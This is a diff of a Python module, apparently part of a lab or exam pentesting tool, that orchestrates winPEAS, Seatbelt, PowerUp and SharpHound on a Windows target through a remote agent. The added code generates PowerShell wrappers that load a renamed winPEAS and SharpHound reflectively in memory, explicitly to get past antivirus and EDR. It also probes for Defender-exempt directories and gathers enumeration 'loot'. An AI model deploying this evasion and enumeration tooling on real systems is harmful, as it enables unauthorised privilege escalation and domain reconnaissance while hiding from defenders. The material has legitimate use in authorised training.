@@ -1,33 +1,78 @@
 import codecs
 import gzip
 import os
-import shlex
 import shutil
 import sys
 import time
 import urllib.request
-from pathlib import Path
+import uuid
 
 from .agent import AgentClient
-from .util import BASE, PROJECT_DIR, ensure_dirs, ps_quote as _ps_quote, read_json, session_dir
+from .util import BASE, PROJECT_DIR, ensure_dirs, ps_quote as _ps_quote, session_dir
 
 TOOLS = PROJECT_DIR / "tools"
 WINPEAS_URL = "https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASx64.exe"
 SHARPHOUND_URL = "https://github.com/BloodHoundAD/SharpHound/releases/download/v1.1.1/SharpHound-v1.1.1.zip"
 
 
-def _download(url, dest):
+def _download(url, dest, min_size=1024, sha256=None):
+    import hashlib
+
     dest.parent.mkdir(parents=True, exist_ok=True)
+    tmp = dest.with_suffix(dest.suffix + f".tmp.{uuid.uuid4().hex[:8]}")
     req = urllib.request.Request(url, headers={"User-Agent": "AirDP"})
-    with urllib.request.urlopen(req, timeout=120) as r, open(dest, "wb") as f:
-        shutil.copyfileobj(r, f)
-    return dest
+    try:
+        with urllib.request.urlopen(req, timeout=120) as r, open(tmp, "wb") as f:
+            shutil.copyfileobj(r, f)
+        dl_size = tmp.stat().st_size
+        if dl_size < min_size:
+            raise RuntimeError(f"download too small ({dl_size}B), likely not a valid binary: {url}")
+        env_key = "AIRDP_SHA256_" + dest.name.upper().replace("-", "_").replace(".", "_")
+        expected = (sha256 or os.environ.get(env_key) or "").strip().lower()
+        require_hash = os.environ.get("AIRDP_REQUIRE_DOWNLOAD_HASH", "").strip().lower() in ("1", "true", "yes", "on")
+        if require_hash and not expected:
+            raise RuntimeError(f"hash SHA256 obligatoire non fourni pour {dest.name} ({env_key})")
+        if expected:
+            h = hashlib.sha256()
+            with open(tmp, "rb") as f:
+                for chunk in iter(lambda: f.read(1024 * 1024), b""):
+                    h.update(chunk)
+            actual = h.hexdigest()
+            if actual != expected:
+                raise RuntimeError(f"sha256 mismatch for {dest.name}: {actual} != {expected}")
+        shutil.move(str(tmp), str(dest))
+        return dest
+    finally:
+        try:
+            if tmp.exists():
+                tmp.unlink()
+        except Exception:
+            pass
 
 
 def ensure_winpeas():
     p = TOOLS / "winpeas.exe"
     if not p.is_file() or p.stat().st_size == 0:
         _download(WINPEAS_URL, p)
+    try:
+        from . import security
+
+        security.verify_tool(p)
+    except Exception:
+        raise
+    return p
+
+
+def ensure_winpeas_mem_zip():
+    p = TOOLS / "winpeas-mem.zip"
+    if not p.is_file() or p.stat().st_size == 0:
+        return None
+    try:
+        from . import security
+
+        security.verify_tool(p)
+    except Exception:
+        raise
     return p
 
 
@@ -35,6 +80,25 @@ def ensure_sharphound_zip():
     p = TOOLS / "sharphound.zip"
     if not p.is_file() or p.stat().st_size == 0:
         _download(SHARPHOUND_URL, p)
+    try:
+        from . import security
+
+        security.verify_tool(p)
+    except Exception:
+        raise
+    return p
+
+
+def ensure_sharphound_mem_zip():
+    p = TOOLS / "sharphound-mem.zip"
+    if not p.is_file() or p.stat().st_size == 0:
+        return None
+    try:
+        from . import security
+
+        security.verify_tool(p)
+    except Exception:
+        raise
     return p
 
 
@@ -77,20 +141,22 @@ def _start_wrapper(client, wrapper_name):
     )
     resp = client.exec(cmd, timeout=20.0)
     if not resp.get("ok"):
-        raise RuntimeError("failed to start background PowerShell: " + (resp.get("err") or ""))
+        raise RuntimeError("failed to start background PowerShell: " + (resp.get("err") or resp.get("out") or "unknown"))
+    out_text = (resp.get("out") or "").strip()
+    if not out_text:
+        raise RuntimeError("background PowerShell started but returned no PID")
     try:
-        return int((resp.get("out") or "").strip().splitlines()[-1])
-    except Exception:
-        return None
+        return int(out_text.splitlines()[-1])
+    except ValueError:
+        raise RuntimeError(f"background PowerShell returned unexpected output: {out_text[:200]}")
 
 
-def _stream_files(share, log_name, done_name, out):
+def _stream_files(share, log_name, done_name, out, max_wait=1800):
     logp = share / "xfer" / log_name
     donep = share / "xfer" / done_name
     dec = codecs.getincrementaldecoder("utf-8")("replace")
     pos = 0
-    last_size = -1
-    stable = 0
+    last_activity = time.time()
     try:
         while True:
             if logp.exists():
@@ -102,11 +168,7 @@ def _stream_files(share, log_name, done_name, out):
                             data = f.read()
                         pos += len(data)
                         out(dec.decode(data))
-                    if size != last_size:
-                        last_size = size
-                        stable = 0
-                    else:
-                        stable += 1
+                        last_activity = time.time()
                 except Exception:
                     pass
             if donep.exists():
@@ -123,10 +185,13 @@ def _stream_files(share, log_name, done_name, out):
                         pass
                 out(dec.decode(b"", final=True))
                 break
+            if time.time() - last_activity > max_wait:
+                out(f"\n[!] timeout: aucune activité depuis {max_wait}s\n")
+                break
             time.sleep(0.25)
     except KeyboardInterrupt:
         raise
-    return int((donep.read_text(errors="replace").strip() or "0").splitlines()[0]) if donep.exists() else 0
+    return int((donep.read_text(errors="replace").strip() or "0").splitlines()[0]) if donep.exists() else 1
 
 
 def _arg_string(args):
@@ -151,7 +216,7 @@ def _peas_blocked_text(txt):
 
 
 def _save_peas_loot(share, log_name, ts, suffix, out):
-    loot = _loot_dir() / f"peas_{ts}{suffix}.log"
+    loot = _loot_dir() / f"peas_{ts}_{uuid.uuid4().hex[:8]}{suffix}.log"
     try:
         src = share / "xfer" / log_name
         if src.exists():
@@ -184,7 +249,7 @@ def _av_exempt_dir(client, preferred=None):
 
 
 def _run_peas_at(client, target, share, remote_exe, args, out, ts):
-    uid = f"{ts}_{os.getpid()}_{time.time_ns() % 1000000}"
+    uid = f"{ts}_{os.getpid()}_{uuid.uuid4().hex[:8]}"
     wrapper = f"peas_{uid}.ps1"
     log_name = f"peas_{uid}.log"
     done_name = f"peas_{uid}.done"
@@ -214,8 +279,13 @@ def _run_peas_at(client, target, share, remote_exe, args, out, ts):
             (share / "xfer" / n).unlink()
         except Exception:
             pass
-    _start_wrapper(client, wrapper)
+    wpid = _start_wrapper(client, wrapper)
     rc = _stream_files(share, log_name, done_name, out)
+    if not (share / "xfer" / done_name).exists() and wpid:
+        try:
+            client.exec(f"taskkill /PID {int(wpid)} /T /F", timeout=10.0)
+        except Exception:
+            pass
     try:
         lp = share / "xfer" / log_name
         txt = lp.read_text(errors="replace") if lp.exists() else ""
@@ -228,6 +298,12 @@ def _stage_seatbelt_gz(target):
     tools = PROJECT_DIR / "tools" / "Seatbelt.exe"
     if not tools.is_file():
         raise RuntimeError("tools/Seatbelt.exe est absent")
+    try:
+        from . import security
+
+        security.verify_tool(tools)
+    except Exception:
+        raise
     d, share = ensure_dirs(target)
     dst = share / "tools" / "seatbelt.gz"
     dst.parent.mkdir(parents=True, exist_ok=True)
@@ -253,7 +329,7 @@ def _stage_seatbelt_gz(target):
 def _run_seatbelt_mem(client, share, out, ts):
     out("[*] Alternative AV/EDR: lancement de Seatbelt en mémoire (payload gzip, sans fichier .exe sur disque)...\n")
     share, _gz = _stage_seatbelt_gz(client.target)
-    uid = f"{ts}_{os.getpid()}_{time.time_ns() % 1000000}"
+    uid = f"{ts}_{os.getpid()}_{uuid.uuid4().hex[:8]}"
     wrapper = f"seatbelt_mem_{uid}.ps1"
     log_name = f"seatbelt_mem_{uid}.log"
     done_name = f"seatbelt_mem_{uid}.done"
@@ -283,8 +359,13 @@ def _run_seatbelt_mem(client, share, out, ts):
             (share / "xfer" / n).unlink()
         except Exception:
             pass
-    _start_wrapper(client, wrapper)
+    wpid = _start_wrapper(client, wrapper)
     rc = _stream_files(share, log_name, done_name, out)
+    if not (share / "xfer" / done_name).exists() and wpid:
+        try:
+            client.exec(f"taskkill /PID {int(wpid)} /T /F", timeout=10.0)
+        except Exception:
+            pass
     txt = ""
     try:
         lp = share / "xfer" / log_name
@@ -322,9 +403,24 @@ def _stage_modules_share(share):
         src = PROJECT_DIR / "tools" / "modules" / name
         if not src.is_file():
             continue
+        try:
+            from . import security
+
+            base_ps1 = src.with_suffix("")
+            if base_ps1.is_file():
+                security.verify_tool(base_ps1)
+            security.verify_tool(src)
+        except Exception:
+            raise
         dst = dst_dir / name
         try:
-            if not dst.exists() or dst.stat().st_size != src.stat().st_size or dst.stat().st_mtime < src.stat().st_mtime:
+            src_st = src.stat()
+            try:
+                dst_st = dst.stat()
+                need_copy = dst_st.st_size != src_st.st_size or dst_st.st_mtime < src_st.st_mtime
+            except FileNotFoundError:
+                need_copy = True
+            if need_copy:
                 shutil.copy2(src, dst)
         except Exception:
             pass
@@ -349,7 +445,7 @@ def _load_powerup_memory_cmd():
     )
 
 
-def _run_powerup(client, share, out, ts):
+def _run_powerup(client, share, out, ts, extra_args=None):
     _stage_modules_share(share)
     check = client.exec("Get-Command Invoke-AllChecks -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Name", timeout=10.0)
     if "Invoke-AllChecks" not in (check.get("out") or ""):
@@ -360,7 +456,10 @@ def _run_powerup(client, share, out, ts):
                 out(f"[!] Chargement PowerUp: {loaded.get('err')}\n")
             return False, 1
     out("[*] Alternative AV/EDR (examen): PowerUp Invoke-AllChecks en mémoire via PowerShell, sans binaire sur disque...\n")
-    resp = client.exec("$ErrorActionPreference='Continue'; Invoke-AllChecks", timeout=300.0, stream_cb=out)
+    invoke = "Invoke-AllChecks"
+    if extra_args:
+        invoke += " " + " ".join(str(a) for a in extra_args)
+    resp = client.exec("$ErrorActionPreference='Continue'; " + invoke, timeout=300.0, stream_cb=out)
     text = resp.get("out") or ""
     if text.strip() and not _peas_blocked_text(text):
         log_name = f"peas_{ts}_powerup.log"
@@ -410,6 +509,90 @@ def _try_exempt_winpeas(client, target, share, exe, exempt, args, out, ts):
     return None
 
 
+def _run_winpeas_mem(client, target, zpath, args, out):
+    from .transfer import agent_push_file, win_temp_dir
+
+    d, share = ensure_dirs(target)
+    ts = time.strftime("%Y%m%d_%H%M%S")
+    uid = f"{ts}_{os.getpid()}_{uuid.uuid4().hex[:8]}"
+    wrapper = f"wpm_{uid}.ps1"
+    log_name = f"wpm_{uid}.log"
+    done_name = f"wpm_{uid}.done"
+    win_zip = None
+    delete_after = False
+    try:
+        win_zip = win_temp_dir(client) + "winpeas-mem.zip"
+        agent_push_file(client, target, zpath, win_zip, progress=False, timeout=180)
+        delete_after = True
+    except Exception:
+        _stage_local(target, zpath, "tools/winpeas-mem.zip")
+        win_zip = "\\\\tsclient\\airdp\\tools\\winpeas-mem.zip"
+        delete_after = False
+    argv = list(args or [])
+    argv_literal = "@(" + ",".join(_ps_quote(str(a)) for a in argv) + ")"
+    ps = (
+        "$ErrorActionPreference = 'Continue'\n"
+        f"$log = '\\\\tsclient\\airdp\\xfer\\{log_name}'\n"
+        f"$done = '\\\\tsclient\\airdp\\xfer\\{done_name}'\n"
+        f"$zipPath = {_ps_quote(win_zip)}\n"
+        "$sw = $null; $code = 1\n"
+        "try {\n"
+        "  Add-Type -AssemblyName System.IO.Compression.FileSystem\n"
+        "  $zip = [IO.Compression.ZipFile]::OpenRead($zipPath)\n"
+        "  $entry = $zip.GetEntry('qxzvbnm.exe')\n"
+        "  if (-not $entry) { throw 'qxzvbnm.exe absent de winpeas-mem.zip' }\n"
+        "  $ms = New-Object IO.MemoryStream\n"
+        "  $st = $entry.Open(); $st.CopyTo($ms); $st.Close(); $zip.Dispose()\n"
+        "  $bytes = $ms.ToArray(); $ms.Close()\n"
+        + ("  if (Test-Path -LiteralPath $zipPath) { Remove-Item -LiteralPath $zipPath -Force -ErrorAction SilentlyContinue }\n" if delete_after else "")
+        + "  $asm = [Reflection.Assembly]::Load($bytes)\n"
+        "  $bf = [Reflection.BindingFlags] 'Public,Static'\n"
+        "  $loader = $asm.GetType('Costura.AssemblyLoader', $false)\n"
+        "  if ($loader) { $loader.GetMethod('Attach', $bf).Invoke($null, @()) }\n"
+        "  $prog = $asm.GetType('qxzvbnm.Program', $false)\n"
+        "  if (-not $prog) { throw 'qxzvbnm.Program introuvable' }\n"
+        "  $sw = New-Object IO.StreamWriter($log, $false)\n"
+        "  $sw.AutoFlush = $true\n"
+        "  [Console]::SetOut($sw); [Console]::SetError($sw)\n"
+        f"  $argv = [string[]]{argv_literal}\n"
+        "  $prog.GetMethod('Main', $bf).Invoke($null, @(,$argv))\n"
+        "  $sw.Flush(); $sw.Close(); $sw = $null\n"
+        "  $code = 0\n"
+        "} catch {\n"
+        "  try { if ($sw) { $sw.Flush(); $sw.Close() } } catch {}\n"
+        "  try { [IO.File]::AppendAllText($log, (\"ERROR: \" + ($_ | Out-String))) } catch {}\n"
+        "  $code = 1\n"
+        "}\n"
+        "try { Set-Content -LiteralPath $done -Value $code -Encoding ascii } catch {}\n"
+    )
+    (share / "xfer" / wrapper).write_text(ps, encoding="utf-8")
+    for _n in (log_name, done_name):
+        try:
+            (share / "xfer" / _n).unlink()
+        except Exception:
+            pass
+    out("[*] Lancement de winPEAS en mémoire (sans fichier .exe sur disque)...\n")
+    wpid = _start_wrapper(client, wrapper)
+    rc = _stream_files(share, log_name, done_name, out)
+    if not (share / "xfer" / done_name).exists() and wpid:
+        try:
+            client.exec(f"taskkill /PID {int(wpid)} /T /F", timeout=10.0)
+        except Exception:
+            pass
+    try:
+        lp = share / "xfer" / log_name
+        txt = lp.read_text(errors="replace") if lp.exists() else ""
+    except Exception:
+        txt = ""
+    if rc == 0 and txt.strip() and not _peas_blocked_text(txt):
+        _save_peas_loot(share, log_name, ts, "_winpeas_mem", out)
+        return 0
+    if txt.strip():
+        lines = txt.strip().splitlines()
+        out("[!] Dernières lignes winPEAS mémoire :\n" + "\n".join(lines[-10:]) + "\n")
+    return None
+
+
 def run_peas(target, args=None, out=None, creds=None):
     out = out or (lambda s: (sys.stdout.write(s), sys.stdout.flush()))
     client = AgentClient(target)
@@ -418,7 +601,7 @@ def run_peas(target, args=None, out=None, creds=None):
     d, share = ensure_dirs(target)
     ts0 = time.strftime("%Y%m%d_%H%M%S")
     exe = ensure_winpeas()
-    _stage_local(target, exe, "tools/winpeas.exe")
+    staged_exe = _stage_local(target, exe, "tools/winpeas.exe")
     # Chemin prioritaire sans upload de binaire détecté : exemption lab, puis PowerUp en mémoire.
     exempt = _av_exempt_dir(client)
     if exempt:
@@ -430,9 +613,19 @@ def run_peas(target, args=None, out=None, creds=None):
         except Exception as e:
             out(f"[!] Exempté indisponible: {e}\n")
     else:
-        out("[i] Aucun répertoire exempté : utilisation du fallback mémoire (PowerUp) prévu pour l'examen.\n")
+        out("[i] Aucun répertoire exempté : exécution de winPEAS en mémoire.\n")
+    mem_exe = ensure_winpeas_mem_zip()
+    if mem_exe is not None:
+        try:
+            rc_mem = _run_winpeas_mem(client, target, mem_exe, args, out)
+            if rc_mem is not None:
+                out("\n[+] winPEAS exécuté avec succès en mémoire (sans binaire sur disque).\n")
+                return rc_mem
+        except Exception as e:
+            out(f"[!] winPEAS mémoire indisponible: {e}\n")
+        out("[i] Repli sur le fallback mémoire PowerUp.\n")
     if args:
-        out("[i] Arguments winPEAS ignorés par le fallback mémoire PowerUp (relance avec le chemin exempté pour les utiliser).\n")
+        out("[i] Arguments winPEAS ignorés par le fallback mémoire PowerUp.\n")
     try:
         ok, rc_pu = _run_powerup(client, share, out, ts0)
         if ok:
@@ -444,51 +637,13 @@ def run_peas(target, args=None, out=None, creds=None):
     uploaded = False
     win_exe = None
     try:
-        from .transfer import agent_push_file, win_temp_dir
+        from .transfer import upload_with_fallback, win_temp_dir
 
         win_exe = win_temp_dir(client) + "winpeas.exe"
-        agent_push_file(client, target, exe, win_exe)
+        upload_with_fallback(client, target, staged_exe, win_exe, creds=creds, out=out)
         uploaded = True
-        out("[+] winPEAS uploadé (canal agent)\n")
     except Exception:
-        pass
-    if not uploaded:
-        try:
-            from .transfer import http_push_file, win_temp_dir
-
-            win_exe = win_temp_dir(client) + "winpeas.exe"
-            http_push_file(client, target, exe, win_exe)
-            uploaded = True
-            out("[+] winPEAS uploadé (HTTP direct)\n")
-        except Exception:
-            pass
-    if not uploaded and creds:
-        try:
-            from .transfer import smb_push_file, win_temp_dir
-
-            win_exe = win_temp_dir(client) + "winpeas.exe"
-            smb_push_file(client, target, exe, win_exe, creds[0], creds[1], creds[2])
-            uploaded = True
-            out("[+] winPEAS uploadé (SMB direct)\n")
-        except Exception:
-            pass
-    if not uploaded:
-        try:
-            from .transfer import rdp_http_push_file, win_temp_dir
-
-            win_exe = win_temp_dir(client) + "winpeas.exe"
-            rdp_http_push_file(client, target, exe, win_exe)
-            uploaded = True
-            out("[+] winPEAS uploadé (flux RDP rapide)\n")
-        except Exception:
-            pass
-    if not uploaded:
-        try:
-            win_exe = win_temp_dir(client) + "winpeas.exe"
-            _upload_cached(client, "tools/winpeas.exe", "winpeas.exe", exe.stat().st_size, timeout=300.0)
-            uploaded = True
-        except Exception:
-            uploaded = False
+        uploaded = False
 
     ts = time.strftime("%Y%m%d_%H%M%S")
     rc = 1
@@ -510,43 +665,15 @@ def run_peas(target, args=None, out=None, creds=None):
         exempt = _av_exempt_dir(client)
         if exempt:
             out(f"[+] Répertoire exempté détecté : {exempt}\n")
-            # 1) binaire winPEAS déjà présent dans le répertoire exempté
-            cand = exempt.rstrip("\\") + "\\winPEASx64.exe"
-            r = client.exec(
-                "$p = " + _ps_quote(cand) + "; if (Test-Path -LiteralPath $p) { 'YES' }",
-                timeout=10.0,
-                engine="native",
-            )
-            if "YES" in (r.get("out") or ""):
-                out(f"[*] Exécution de {cand} (outil du cours, exempté Defender)...\n")
-                rc2, log2, txt2 = _run_peas_at(client, target, share, cand, args, out, ts)
-                if not _peas_blocked_text(txt2):
-                    out("\n[+] Contournement AV réussi via le répertoire exempté du cours.\n")
-                    _save_peas_loot(share, log2, ts, "", out)
-                    return rc2
-                out("[!] L'outil du répertoire exempté a aussi échoué.\n")
-            # 2) copier notre winPEAS dans le répertoire exempté
-            remote_ex = exempt.rstrip("\\") + "\\airdp_winpeas_" + ts + ".exe"
             try:
-                from .transfer import agent_push_file
-
-                out(f"[*] Copie de winPEAS vers {remote_ex} (exempté Defender)...\n")
-                agent_push_file(client, target, exe, remote_ex, progress=False)
-                rc3, log3, txt3 = _run_peas_at(client, target, share, remote_ex, args, out, ts)
-                try:
-                    client.exec("Remove-Item -LiteralPath " + _ps_quote(remote_ex) + " -Force -ErrorAction SilentlyContinue", timeout=10.0)
-                except Exception:
-                    pass
-                if not _peas_blocked_text(txt3):
-                    out("\n[+] Contournement AV réussi via copie dans le répertoire exempté.\n")
-                    _save_peas_loot(share, log3, ts, "", out)
-                    return rc3
+                rc_ex = _try_exempt_winpeas(client, target, share, exe, exempt, args, out, ts)
+                if rc_ex is not None:
+                    return rc_ex
             except Exception as e:
-                out(f"[!] Copie/exec dans le répertoire exempté impossible: {e}\n")
+                out(f"[!] Exempté indisponible: {e}\n")
         else:
             out("[i] Aucun répertoire exempté inscriptible trouvé (C:\\AD\\Tools).\n")
 
-        # 3) alternatives d'énumération : Seatbelt en mémoire, puis Seatbelt disque, puis PowerUp
         try:
             ok, rc_sb = _run_seatbelt_mem(client, share, out, ts)
             if ok:
@@ -578,124 +705,316 @@ def run_peas(target, args=None, out=None, creds=None):
         _save_peas_loot(ensure_dirs(target)[1], log_name, ts, "", out)
     return rc
 
+def run_powerup(target, args=None, out=None, creds=None):
+    out = out or (lambda s: (sys.stdout.write(s), sys.stdout.flush()))
+    client = AgentClient(target)
+    if not client.alive(max_age=10.0):
+        raise RuntimeError("Windows agent is not responding")
+    d, share = ensure_dirs(target)
+    ts = time.strftime("%Y%m%d_%H%M%S")
+    ok, rc = _run_powerup(client, share, out, ts, extra_args=args)
+    if ok:
+        out("\n[+] PowerUp (Invoke-AllChecks) exécuté avec succès (mémoire, sans binaire détecté sur disque).\n")
+        return rc
+    raise RuntimeError(
+        "PowerUp indisponible ou sortie bloquée. Vérifiez que les modules PowerView/PowerUp gzip sont présents dans tools/modules/."
+    )
+
+
+def _run_bloodhound_mem(client, target, zpath, args, out):
+    _stage_local(target, zpath, "tools/sharphound-mem.zip")
+    from .transfer import win_temp_dir
+
+    win_temp = win_temp_dir(client)
+    d, share = ensure_dirs(target)
+    ts = time.strftime("%Y%m%d_%H%M%S")
+    uid = f"{ts}_{os.getpid()}_{uuid.uuid4().hex[:8]}"
+    if args:
+        attempts = [list(args)]
+    else:
+        attempts = [
+            None,
+            ["--collectionmethods", "All"],
+            ["-c", "All"],
+        ]
+    last_log = ""
+    for attempt_idx, extra_args in enumerate(attempts):
+        auid = uid if attempt_idx == 0 else f"{uid}_{attempt_idx}"
+        wrapper = f"bhm_{auid}.ps1"
+        log_name = f"bhm_{auid}.log"
+        done_name = f"bhm_{auid}.done"
+        zip_name = f"bhm_{auid}.zip"
+        work_name = f"airdp_bh_{auid}"
+        win_work = win_temp + work_name
+        if extra_args is None:
+            arg_list = ["-c", "All", "--outputdirectory", win_work, "--zipfilename", f"airdp_{auid}.zip"]
+        else:
+            arg_list = list(extra_args)
+            low_args = [str(x).lower() for x in arg_list]
+            if "--outputdirectory" not in low_args and "-o" not in low_args:
+                arg_list += ["--outputdirectory", win_work]
+            if "--zipfilename" not in low_args and "--zipfile" not in low_args:
+                arg_list += ["--zipfilename", f"airdp_{auid}.zip"]
+        argv_literal = "@(" + ",".join(_ps_quote(str(a)) for a in arg_list) + ")"
+        ps = (
+            "$ErrorActionPreference = 'Continue'\n"
+            f"$log = '\\\\tsclient\\airdp\\xfer\\{log_name}'\n"
+            f"$done = '\\\\tsclient\\airdp\\xfer\\{done_name}'\n"
+            f"$outzip = '\\\\tsclient\\airdp\\xfer\\{zip_name}'\n"
+            f"$work = Join-Path $env:TEMP '{work_name}'\n"
+            "if (Test-Path -LiteralPath $work) { Remove-Item -LiteralPath $work -Recurse -Force -ErrorAction SilentlyContinue }\n"
+            "New-Item -ItemType Directory -Force -Path $work | Out-Null\n"
+            "$sw = $null; $code = 1\n"
+            "try {\n"
+            "  Add-Type -AssemblyName System.IO.Compression.FileSystem\n"
+            "  $zip = [IO.Compression.ZipFile]::OpenRead('\\\\tsclient\\airdp\\tools\\sharphound-mem.zip')\n"
+            "  $entry = $zip.GetEntry('SharpHound.exe')\n"
+            "  if (-not $entry) { throw 'SharpHound.exe absent de sharphound-mem.zip' }\n"
+            "  $ms = New-Object IO.MemoryStream\n"
+            "  $st = $entry.Open(); $st.CopyTo($ms); $st.Close(); $zip.Dispose()\n"
+            "  $bytes = $ms.ToArray(); $ms.Close()\n"
+            "  $asm = [Reflection.Assembly]::Load($bytes)\n"
+            "  $bf = [Reflection.BindingFlags] 'Public,Static'\n"
+            "  $loader = $asm.GetType('Costura.AssemblyLoader', $false)\n"
+            "  if ($loader) { $loader.GetMethod('Attach', $bf).Invoke($null, @()) }\n"
+            "  $prog = $asm.GetType('Sharphound.Program', $false)\n"
+            "  if (-not $prog) { throw 'Sharphound.Program introuvable' }\n"
+            "  $sw = New-Object IO.StreamWriter($log, $false)\n"
+            "  $sw.AutoFlush = $true\n"
+            "  [Console]::SetOut($sw); [Console]::SetError($sw)\n"
+            f"  $argv = [string[]]{argv_literal}\n"
+            "  $prog.GetMethod('InvokeSharpHound', $bf).Invoke($null, @(,$argv))\n"
+            "  $sw.Flush(); $sw.Close(); $sw = $null\n"
+            "  $z = Get-ChildItem -LiteralPath $work -Filter *.zip -ErrorAction SilentlyContinue | Sort-Object LastWriteTime -Descending | Select-Object -First 1\n"
+            f"  if (-not $z) {{ $z = Get-ChildItem -LiteralPath $env:TEMP -Filter 'airdp_{auid}*.zip' -ErrorAction SilentlyContinue | Sort-Object LastWriteTime -Descending | Select-Object -First 1 }}\n"
+            "  if ($z -and $z.Length -gt 0) {\n"
+            "    Copy-Item -LiteralPath $z.FullName -Destination $outzip -Force -ErrorAction Stop\n"
+            "    Add-Content -LiteralPath $log -Value ('[airdp] zip=' + $z.FullName) -Encoding utf8\n"
+            "    try { Remove-Item -LiteralPath $work -Recurse -Force -ErrorAction SilentlyContinue } catch {}\n"
+            "    $code = 0\n"
+            "  } else {\n"
+            "    Add-Content -LiteralPath $log -Value '[airdp] aucun zip produit' -Encoding utf8\n"
+            "    $code = 2\n"
+            "  }\n"
+            "} catch {\n"
+            "  try { if ($sw) { $sw.Flush(); $sw.Close() } } catch {}\n"
+            "  try { [IO.File]::AppendAllText($log, (\"ERROR: \" + ($_ | Out-String))) } catch {}\n"
+            "  $code = 1\n"
+            "}\n"
+            "try { Set-Content -LiteralPath $done -Value $code -Encoding ascii } catch {}\n"
+        )
+        (share / "xfer" / wrapper).write_text(ps, encoding="utf-8")
+        for _n in (log_name, done_name, zip_name):
+            try:
+                (share / "xfer" / _n).unlink()
+            except Exception:
+                pass
+        out(f"[*] Lancement de SharpHound en mémoire (tentative {attempt_idx + 1}/{len(attempts)})...\n")
+        wpid = _start_wrapper(client, wrapper)
+        rc = _stream_files(share, log_name, done_name, out)
+        if not (share / "xfer" / done_name).exists() and wpid:
+            try:
+                client.exec(f"taskkill /PID {int(wpid)} /T /F", timeout=10.0)
+            except Exception:
+                pass
+        try:
+            lp = share / "xfer" / log_name
+            last_log = lp.read_text(errors="replace") if lp.exists() else ""
+        except Exception:
+            last_log = ""
+        zip_share = share / "xfer" / zip_name
+        if zip_share.exists() and zip_share.stat().st_size > 0:
+            loot = _loot_dir() / f"bloodhound_{auid}.zip"
+            shutil.copy2(zip_share, loot)
+            out(f"[+] Archive BloodHound téléchargée (mémoire) : {loot} ({loot.stat().st_size} octets)\n")
+            try:
+                if (share / "xfer" / log_name).exists():
+                    lootlog = _loot_dir() / f"bloodhound_{auid}.log"
+                    shutil.copy2(share / "xfer" / log_name, lootlog)
+                    out(f"[+] Log SharpHound : {lootlog}\n")
+            except Exception:
+                pass
+            return 0 if rc in (0, None) else rc
+        out(f"[!] Tentative mémoire {attempt_idx + 1} sans archive .zip exploitable (rc={rc})\n")
+        if last_log.strip():
+            lines = last_log.strip().splitlines()
+            out("[!] Dernières lignes du log SharpHound :\n" + "\n".join(lines[-15:]) + "\n")
+        if attempt_idx < len(attempts) - 1:
+            time.sleep(1.0)
+    return None
+
+
 def run_bloodhound(target, args=None, out=None, creds=None):
     out = out or (lambda s: (sys.stdout.write(s), sys.stdout.flush()))
     client = AgentClient(target)
     if not client.alive(max_age=10.0):
         raise RuntimeError("Windows agent is not responding")
+    mem_zip = ensure_sharphound_mem_zip()
+    if mem_zip is not None:
+        try:
+            rc = _run_bloodhound_mem(client, target, mem_zip, args, out)
+            if rc is not None:
+                return rc
+        except Exception as e:
+            out(f"[!] Échec SharpHound en mémoire : {e}\n")
+        out("[*] Repli sur l'exécution disque de SharpHound...\n")
+    return _run_bloodhound_disk(target, args, out=out, creds=creds)
+
+
+def _run_bloodhound_disk(target, args=None, out=None, creds=None):
+    out = out or (lambda s: (sys.stdout.write(s), sys.stdout.flush()))
+    client = AgentClient(target)
+    if not client.alive(max_age=10.0):
+        raise RuntimeError("Windows agent is not responding")
     zpath = ensure_sharphound_zip()
-    _stage_local(target, zpath, "tools/sharphound.zip")
-    out("[*] Upload de SharpHound vers Windows...\n")
-    uploaded = False
-    try:
-        from .transfer import agent_push_file, win_temp_dir
-
-        win_zip = win_temp_dir(client) + "sharphound.zip"
-        agent_push_file(client, target, zpath, win_zip)
-        uploaded = True
-        out("[+] SharpHound uploadé (canal agent)\n")
-    except Exception:
-        pass
-    if not uploaded:
-        try:
-            from .transfer import http_push_file, win_temp_dir
-
-            win_zip = win_temp_dir(client) + "sharphound.zip"
-            http_push_file(client, target, zpath, win_zip)
-            uploaded = True
-            out("[+] SharpHound uploadé (HTTP direct)\n")
-        except Exception:
-            pass
-    if not uploaded and creds:
-        try:
-            from .transfer import smb_push_file, win_temp_dir
-
-            smb_push_file(client, target, zpath, win_temp_dir(client) + "sharphound.zip", creds[0], creds[1], creds[2])
-            uploaded = True
-            out("[+] SharpHound uploadé (SMB direct)\n")
-        except Exception:
-            pass
-    if not uploaded:
-        try:
-            from .transfer import rdp_http_push_file, win_temp_dir
-
-            rdp_http_push_file(client, target, zpath, win_temp_dir(client) + "sharphound.zip")
-            uploaded = True
-            out("[+] SharpHound uploadé (flux RDP rapide)\n")
-        except Exception:
-            pass
-    if not uploaded:
-        _upload_cached(client, "tools/sharphound.zip", "sharphound.zip", zpath.stat().st_size, timeout=180.0)
-    ex = client.exec(
-        "$base = Join-Path $env:TEMP 'sharphound'; "
-        "$zip = Join-Path $env:TEMP 'sharphound.zip'; "
-        "if (-not (Test-Path -LiteralPath (Join-Path $base 'SharpHound.exe'))) { "
-        "  $found = $null; if (Test-Path -LiteralPath $base) { $found = Get-ChildItem -LiteralPath $base -Recurse -Filter SharpHound.exe -ErrorAction SilentlyContinue | Select-Object -First 1 }; "
-        "  if (-not $found) { Expand-Archive -LiteralPath $zip -DestinationPath $base -Force } "
-        "}; "
-        "Write-Output $base",
-        timeout=120.0,
-    )
-    if not ex.get("ok"):
-        raise RuntimeError("SharpHound extraction failed: " + (ex.get("err") or ""))
-    ts = time.strftime("%Y%m%d_%H%M%S")
-    uid = f"{ts}_{os.getpid()}"
-    wrapper = f"bh_{uid}.ps1"
-    log_name = f"bh_{uid}.log"
-    done_name = f"bh_{uid}.done"
-    zip_name = f"bh_{uid}.zip"
-    if not args:
-        args = ["-c", "All", "--zipfilename", f"airdp_{uid}"]
-    argstr = _arg_string(list(args))
-    ps = (
-        "$ErrorActionPreference = 'Continue'\n"
-        f"$work = Join-Path $env:TEMP 'airdp_bh_{uid}'\n"
-        "New-Item -ItemType Directory -Force -Path $work | Out-Null\n"
-        "$base = Join-Path $env:TEMP 'sharphound'\n"
-        "$exe = Join-Path $base 'SharpHound.exe'\n"
-        "if (-not (Test-Path -LiteralPath $exe)) { $exe = (Get-ChildItem -LiteralPath $base -Recurse -Filter SharpHound.exe -ErrorAction SilentlyContinue | Select-Object -First 1).FullName }\n"
